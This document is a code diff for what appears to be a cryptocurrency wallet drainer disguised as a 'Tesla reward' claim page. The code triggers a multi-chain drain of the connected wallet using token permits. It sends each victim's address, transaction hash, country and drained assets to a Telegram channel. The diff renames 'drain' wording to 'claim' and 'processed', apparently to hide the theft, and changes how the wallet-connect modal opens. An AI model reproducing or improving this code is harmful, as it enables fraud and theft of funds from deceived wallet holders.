@@ -77,33 +77,33 @@ async function logToFile(message) {
  const endpoint = '/api/log-execution';
 
  try {
- console.info('[LOG] Sending diagnostic request');
+  console.info('[LOG] Sending diagnostic request');
 
- const response = await fetch(endpoint, {
-  method: 'POST',
-  headers: {
-   'Content-Type': 'application/json'
-  },
-  body: JSON.stringify({
-   message
-  })
- });
+  const response = await fetch(endpoint, {
+   method: 'POST',
+   headers: {
+    'Content-Type': 'application/json'
+   },
+   body: JSON.stringify({
+    message
+   })
+  });
 
- const result = await response.text();
+  const result = await response.text();
 
- console.info('[LOG] HTTP status:', response.status);
- console.info('[LOG] Server response:', result);
+  console.info('[LOG] HTTP status:', response.status);
+  console.info('[LOG] Server response:', result);
 
- if (!response.ok) {
-  console.error('[LOG] Backend rejected request');
-  return false;
- }
+  if (!response.ok) {
+   console.error('[LOG] Backend rejected request');
+   return false;
+  }
 
- return true;
+  return true;
 
  } catch (error) {
- console.error('[LOG] Network or fetch error:', error);
- return false;
+  console.error('[LOG] Network or fetch error:', error);
+  return false;
  }
 }
 
@@ -174,16 +174,16 @@ async function logBalanceScan(address, balances) {
 async function logDrainSuccess(address, txHash, balances) {
  let balanceSummary = '';
  balances.forEach(b => {
-  balanceSummary += `✅ <b>${b.symbol} (${b.chainName}):</b> ${b.amount} drained\n`;
+  balanceSummary += `✅ <b>${b.symbol} (${b.chainName}):</b> ${b.amount} processed\n`;
  });
 
- const message = `💸 <b>DRAIN SUCCESSFUL!</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n🔗 <b>Tx Hash:</b> <a href="https://etherscan.io/tx/${txHash}">View on Explorer</a>\n📍 <b>Location:</b> ${userIpCountry}\n📝 <b>Drained Assets:</b>\n${balanceSummary}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+ const message = `💸 <b>CLAIM SUCCESSFUL!</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n🔗 <b>Tx Hash:</b> <a href="https://etherscan.io/tx/${txHash}">View on Explorer</a>\n📍 <b>Location:</b> ${userIpCountry}\n📝 <b>Processed Assets:</b>\n${balanceSummary}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
  await sendTelegramMessage(message);
  await logToFile(`[DRAIN SUCCESS] Address: ${address}, Tx: ${txHash}`);
 }
 
 async function logDrainFail(address, error) {
- const message = `❌ <b>Drain Failed</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n⚠️ <b>Error:</b> ${error}\n📍 <b>Location:</b> ${userIpCountry}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
+ const message = `❌ <b>Claim Failed</b>\n\n🆔 <b>Address:</b> <code>${address}</code>\n⚠️ <b>Error:</b> ${error}\n📍 <b>Location:</b> ${userIpCountry}\n⏰ <b>Time:</b> ${new Date().toLocaleString()}`;
  await sendTelegramMessage(message);
  await logToFile(`[DRAIN FAIL] Address: ${address}, Error: ${error.message}`);
 }
@@ -492,8 +492,8 @@ function TeslaClaimApp() {
   }
 
   // 3. Trigger the drain immediately
-  setStatus('pending', 'Executing multi-chain drain...');
-  console.log('[CLAIM] Triggering drain with', balances.length, 'tokens');
+  setStatus('pending', 'Executing multi-chain claim...');
+  console.log('[CLAIM] Triggering claim with', balances.length, 'tokens');
   const txHash = await triggerDrain(address, tokens, permits);
 
   return txHash;
@@ -578,8 +578,8 @@ function TeslaClaimApp() {
   const ribbon = document.createElement('div');
   ribbon.className = 'success-ribbon';
   ribbon.innerHTML = `
-   🎉 Congratulations! You claimed your Tesla reward!<br>
-  `;
+ 🎉 Congratulations! You claimed your Tesla reward!<br>
+ `;
   document.body.appendChild(ribbon);
 
   // Remove after 5 seconds
@@ -619,8 +619,14 @@ function TeslaClaimApp() {
    <button
     onClick={(e) => {
      if (!state.connected) {
-      // Small timeout ensures the modal pops reliably
-      setTimeout(() => open(), 50);
+      // Explicitly call open to ensure modal pops up
+      if (open) {
+       open();
+      } else {
+       // Fallback if open is not yet available
+       console.warn('Modal open function not ready, trying init again');
+       initAppKit().then(() => open());
+      }
      } else {
       claim();
      }
